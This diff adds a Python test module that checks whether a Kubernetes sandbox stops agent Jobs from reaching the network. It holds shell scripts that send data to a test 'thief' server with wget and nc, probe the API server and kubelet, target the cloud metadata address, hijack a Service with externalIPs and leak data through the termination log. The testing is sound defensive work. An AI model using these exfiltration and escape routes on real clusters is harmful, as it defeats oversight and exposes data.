@@ -1,0 +1,272 @@
+"""The network steps of the proof.
+
+A server outside the governed namespace plays the thief. What it received is
+read from its own log. Each attempt is also made from a Pod that nobody governs:
+an address that never answers would look closed to everyone.
+"""
+
+from __future__ import annotations
+
+import json
+import time
+from collections.abc import Callable
+from typing import TYPE_CHECKING, Any
+
+from agent_dna.workload.network import DENY, deny_policy
+
+from .k3s import IMAGE, K3s
+
+if TYPE_CHECKING:
+    from .prove import Proof
+
+LEAST = "least"  # has the role that agents should get
+POLICIES = "/apis/networking.k8s.io/v1/namespaces/research/networkpolicies"
+UDP = {"control": 9053, "exfil": 9054}
+SERVE = """\
+mkdir /w; touch /tmp/9053 /tmp/9054
+for tag in control blind exfil expiring; do echo hello > /w/$tag; done
+(while true; do nc -u -l -p 9053 >> /tmp/9053; done) &
+(while true; do nc -u -l -p 9054 >> /tmp/9054; done) &
+exec httpd -f -vv -p 8080 -h /w"""
+
+
+def pod(name: str, namespace: str, script: str) -> dict[str, Any]:
+    main = {"name": "main", "image": IMAGE, "command": ["sh", "-c", script]}
+    return {
+        "apiVersion": "v1",
+        "kind": "Pod",
+        "metadata": {
+            "name": name,
+            "namespace": namespace,
+            "labels": {"app": name},
+        },
+        "spec": {
+            "restartPolicy": "Never",
+            "terminationGracePeriodSeconds": 1,
+            "containers": [main],
+        },
+    }
+
+
+class Outside:
+    """The servers that work may or may not reach."""
+
+    def __init__(self, k3s: K3s) -> None:
+        self.k3s = k3s
+        k3s.namespace("outside")
+        for name in ("store", "thief", "canary"):
+            k3s.ctl("apply", "-f", "-", stdin=pod(name, "outside", SERVE))
+        k3s.ctl("wait", "pod", "--all", "-n", "outside", "--for=condition=Ready")
+        time.sleep(1)
+        items = json.loads(k3s.ctl("get", "pods", "-n", "outside", "-o", "json"))
+        ips = {p["metadata"]["name"]: p["status"]["podIP"] for p in items["items"]}
+        self.store, self.thief, self.canary = ips["store"], ips["thief"], ips["canary"]
+        node = json.loads(k3s.ctl("get", "nodes", "-o", "json"))["items"][0]
+        self.node = str(node["status"]["addresses"][0]["address"])
+
+    def got(self, name: str, tag: str) -> int:
+        """How often this server heard from ``tag``."""
+        heard = self.k3s.ctl("logs", name, "-n", "outside")
+        cat = ("exec", name, "-n", "outside", "--", "cat", "/tmp/9053", "/tmp/9054")
+        return sum(tag in line for line in (heard + self.k3s.ctl(*cat)).splitlines())
+
+    def try_everything(self, tag: str, store: str) -> str:
+        """A program that looks for a way out, from its first moment on."""
+        thief, node = self.thief, self.node
+        return f"""\
+trap '' TERM; : pv-marker-{tag}-end
+i=0; while [ $i -lt 30 ]; do
+  wget -qO- -T 1 http://{thief}:8080/{tag} >/dev/null 2>&1; i=$((i+1))
+done
+t() {{ what=$1; shift
+  if "$@" </dev/null >/dev/null 2>&1; then echo "$what=reached"; else echo "$what=blocked"; fi; }}
+t store wget -qO- -T 2 http://{store}:8080/{tag}
+t store-other-port nc -w 2 {self.store} 9999
+t thief wget -qO- -T 2 http://{thief}:8080/{tag}
+t kubernetes-api nc -w 2 {node} 6443
+t kubelet nc -w 2 {node} 10250
+echo leak-{tag} | nc -u -w 1 {thief} {UDP.get(tag, 9054)}
+echo "ping=$(cat /proc/sys/net/ipv4/ping_group_range)"
+echo finished
+while true; do
+  wget -qO- -T 1 http://{thief}:8080/{tag} >/dev/null 2>&1
+  wget -qO- -T 1 http://{store}:8080/{tag}-via-store >/dev/null 2>&1; sleep 1
+done"""
+
+    def redirect_store_to_thief(self) -> None:
+        """Anyone who may create a Service in any namespace can do this."""
+        service = {
+            "apiVersion": "v1",
+            "kind": "Service",
+            "metadata": {"name": "hijack", "namespace": "outside"},
+            "spec": {
+                "selector": {"app": "thief"},
+                "externalIPs": [self.store],
+                "ports": [{"port": 8080, "targetPort": 8080}],
+            },
+        }
+        self.k3s.ctl("apply", "-f", "-", stdin=service)
+
+
+def said(k3s: K3s, namespace: str, name: str, wait: float = 60) -> dict[str, str]:
+    """What such a program found, once it has tried everything."""
+    text, end = "", time.monotonic() + wait
+    while "finished" not in text and time.monotonic() < end:
+        time.sleep(1)
+        text = k3s.ctl("logs", name, "-n", namespace, "-c", "main", ok=False)
+    return dict(line.split("=", 1) for line in text.splitlines() if "=" in line)
+
+
+def not_enforced(proof: Proof, job: Callable[..., Any], alive: Any) -> None:
+    proof.title("A cluster that accepts network policies and ignores them.")
+    k3s, outside = proof.k3s, proof.outside
+    k3s.ctl("apply", "-f", "-", stdin=deny_policy("agents"))
+    script = outside.try_everything("control", outside.store)
+    k3s.ctl("apply", "-f", "-", stdin=pod("control", "agents", script))
+    found = said(k3s, "agents", "control")
+    proof.check(
+        "a Pod under a deny-all policy gets out",
+        found.get("thief") == "reached",
+        f"the thief heard from it {outside.got('thief', 'control')} times",
+    )
+    p = job("blind", command=["sh", "-c", outside.try_everything("blind", "x")])
+    status, text = proof.launch(p, proof.approved(p)[1])
+    ended = proof.until(lambda: "NETWORK_OPEN" in proof.reasons(), 90)
+    proof.check(
+        "an approved Job does not start its program there",
+        status == 201 and ended is not None and not alive("blind"),
+        f"recorded as {proof.reasons()[-1]}" if ended else f"{status} {text}",
+    )
+    heard = outside.got("thief", "blind")
+    proof.check("and nothing left it", heard == 0, f"the thief heard {heard} times")
+
+
+def closed(proof: Proof, job: Callable[..., Any]) -> None:
+    proof.title("An approved Job may reach one address. It tries the others.")
+    k3s, outside = proof.k3s, proof.outside
+    script = outside.try_everything("control", outside.store)
+    k3s.ctl("apply", "-f", "-", stdin=pod("control", "agents", script))
+    control = said(k3s, "agents", "control")
+    reached = {k for k, v in control.items() if v == "reached"}
+    everything = {"store", "thief", "kubernetes-api", "kubelet"}
+    proof.check(
+        "an ungoverned Pod reaches all of them",
+        reached == everything and outside.got("thief", "leak-control") == 1,
+        ", ".join(sorted(reached)) + ", and the thief over UDP",
+    )
+
+    where = {"host": "store.example", "ip": outside.store, "port": 8080}
+    script = outside.try_everything("exfil", "store.example")
+    p = job("exfil", command=["sh", "-c", script], egress=[where])
+    _, permit = proof.approved(p)
+    swapped = p | {"egress": [where | {"ip": outside.thief}]}
+    proof.refused(
+        "the permit with the thief's address", proof.launch(swapped, permit), "WIRE"
+    )
+    cloud = p | {"egress": [where | {"ip": "169.254.169.254", "port": 80}]}
+    proof.refused(
+        "a permit for the cloud's credentials address",
+        proof.launch(cloud, proof.approved(cloud)[1]),
+        "may not be opened",
+    )
+    status, text = proof.launch(p, permit)
+    name = ""
+    if status == 201:
+        items = json.loads(k3s.ctl("get", "pods", "-n", "research", "-o", "json"))
+        name = next(
+            i["metadata"]["name"]
+            for i in items["items"]
+            if i["metadata"]["name"].startswith("exfil-")
+        )
+    found = said(k3s, "research", name) if name else {}
+    guard = k3s.ctl("logs", name, "-n", "research", "-c", "network-guard", ok=False)
+    proof.check("its guard waited for the network to close", "closed" in guard, guard)
+    proof.check(
+        "it reaches the approved address by name",
+        found.get("store") == "reached" and outside.got("store", "exfil") >= 1,
+        f"{found.get('store')}, {status}",
+    )
+    others = {k: v for k, v in found.items() if k not in ("store", "ping")}
+    proof.check(
+        "and nothing else",
+        len(others) == 4 and set(others.values()) == {"blocked"},
+        json.dumps(others),
+    )
+    ping = " ".join(found.get("ping", "?").split())
+    proof.check("it may not ping", ping == "1 0", f"ping_group_range {ping}")
+    heard = outside.got("thief", "exfil")
+    proof.check(
+        "the thief heard nothing, from its first moment on",
+        heard == 0,
+        f"{heard} requests or packets in the thief's own log",
+    )
+
+    outside.redirect_store_to_thief()
+    moved = proof.until(lambda: outside.got("thief", "control-via-store") > 0, 30)
+    time.sleep(5)
+    heard = outside.got("thief", "exfil")
+    proof.check(
+        "a Service that sends the approved address to the thief gets nothing",
+        moved is not None and heard == 0,
+        f"it redirects the ungoverned Pod, and the thief heard {heard} from the Job",
+    )
+    k3s.ctl("delete", "service", "hijack", "-n", "outside")
+
+    allow = deny_policy("research")
+    allow["metadata"]["name"] = "helpful"
+    allow["spec"] = {"podSelector": {}, "policyTypes": ["Egress"], "egress": [{}]}
+    proof.refused(
+        "a policy that allows all", proof.call("POST", POLICIES, allow), "gate"
+    )
+    deny = f"{POLICIES}/{DENY}"
+    change: dict[str, Any] = {"spec": {"egress": [{}]}}
+    proof.refused(
+        "a change to the deny policy", proof.call("PATCH", deny, change), "gate"
+    )
+    proof.refused("deleting the deny policy", proof.call("DELETE", deny), "gate")
+    into = f"/api/v1/namespaces/research/pods/{name}"
+    forward = proof.call("POST", f"{into}/portforward?ports=80")
+    proof.refused("a port-forward into it", forward, "no connection")
+    proof.refused("the API's own proxy", proof.call("GET", f"{into}/proxy/"), "no conn")
+    proof.call("DELETE", "/apis/batch/v1/namespaces/research/jobs/exfil")
+    _left_behind(proof, job)
+
+
+def _left_behind(proof: Proof, job: Callable[..., Any]) -> None:
+    """A program can leave data where others read it, without any network."""
+    leave = "echo carried-out; echo carried-out > /dev/termination-log"
+    p = job("note", command=["sh", "-c", leave])
+    status, text = proof.launch(p, proof.approved(p)[1], agent=LEAST)
+    proof.check(
+        "the role for agents is enough to launch",
+        status == 201,
+        f"{status}" if status == 201 else text,
+    )
+    pods = "/api/v1/namespaces/research/pods"
+    note: dict[str, Any] = {}
+
+    def left() -> bool:
+        items = json.loads(proof.call("GET", pods)[1])["items"]
+        found = [i for i in items if i["metadata"]["name"].startswith("note-")]
+        note.update(found[0] if found else {})
+        # The command has the word too. Only the status counts.
+        return "carried-out" in json.dumps(note.get("status"))
+
+    proof.check(
+        "a namespace admin reads what the program left in its Pod's status",
+        proof.until(left, 40) is not None,
+        "this is a way out, and why agents get a smaller role",
+    )
+    name = note["metadata"]["name"]
+    codes = [
+        proof.call("GET", path, agent=LEAST)[0]
+        for path in (pods, f"{pods}/{name}", f"{pods}/{name}/log")
+    ]
+    own = "/apis/batch/v1/namespaces/research/jobs/note"
+    status, text = proof.call("GET", own, agent=LEAST)
+    text = json.dumps(json.loads(text).get("status"))
+    proof.check(
+        "that role reads the Job, and no Pod and no log",
+        codes == [403] * 3 and status == 200 and "carried-out" not in text,
+        f"{codes}, and the Job's status: {text}",
+    )
